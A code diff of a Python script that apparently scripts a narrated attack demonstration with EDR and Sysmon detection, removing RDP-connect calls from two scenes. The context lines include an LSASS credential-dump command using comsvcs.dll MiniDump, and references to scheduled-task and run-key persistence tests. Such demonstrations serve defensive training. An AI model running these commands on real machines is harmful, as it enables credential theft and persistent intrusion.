@@ -167,8 +167,7 @@ def s02_entry():
 
 
 def s03_memory():
-    b = connect_rdp()
-    b += red("The fast way", "Every password in use sits in one process: LSASS. He reaches straight for its memory.")
+    b = red("The fast way", "Every password in use sits in one process: LSASS. He reaches straight for its memory.")
     b += rdp(["cls", "$p=(Get-Process lsass).Id",
               "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump $p C:\\Windows\\Temp\\lsass.dmp full"], hold=6)
     b += red("The door is guarded", "The EDR cut him off at the word. A careful man does not push a guarded door twice.", status="BLOCKED")
@@ -202,7 +201,7 @@ def s04_bait():
 
 def s05_hold():
     b = red("If they throw him out", "A scheduled task and a run key: two ways back, both looking like nothing.")
-    b = connect_rdp() + hidden(rdp(["schtasks /Delete /TN spawn /F *> $null; cls"], hold=3)) + b
+    b = hidden(rdp(["schtasks /Delete /TN spawn /F *> $null; cls"], hold=3)) + b
     b += rdp(["cls"], hold=1) + atomic("T1053.005-2", hold=8) + atomic("T1547.001-1", hold=8)
     b += sysmon("\"/Create /SC ONCE\"")
     b += red("What he came for", "The payroll of the company, packed with a tool Windows ships with.")
